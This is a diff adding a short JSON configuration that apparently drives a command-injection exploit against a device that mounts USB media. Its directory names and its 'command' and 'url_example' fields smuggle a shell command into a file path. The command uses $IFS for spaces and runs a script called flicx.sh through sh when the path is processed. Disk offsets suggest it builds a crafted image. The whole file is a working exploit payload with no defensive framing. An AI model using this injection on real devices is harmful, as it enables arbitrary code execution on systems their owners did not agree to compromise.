@@ -1,0 +1,15 @@
+{
+  "variant": "a",
+  "script_name": "flicx.sh",
+  "flic_name": "flicx.mp4",
+  "directories": [
+    "flic;sh$IFS$(find$IFS",
+    "media$IFS-name${IFS}flicx.sh);#"
+  ],
+  "url_example": "/media/ABCD-1234/flic;sh$IFS$(find$IFS/media$IFS-name${IFS}flicx.sh);#/flicx.mp4",
+  "command": "/media/ABCD-1234/flic;sh$IFS$(find$IFS/media$IFS-name${IFS}flicx.sh);#/flicx.mp4",
+  "boot_offset": 8192,
+  "root_offset": 12288,
+  "flic_size": 12503,
+  "script": "flicx.sh"
+}
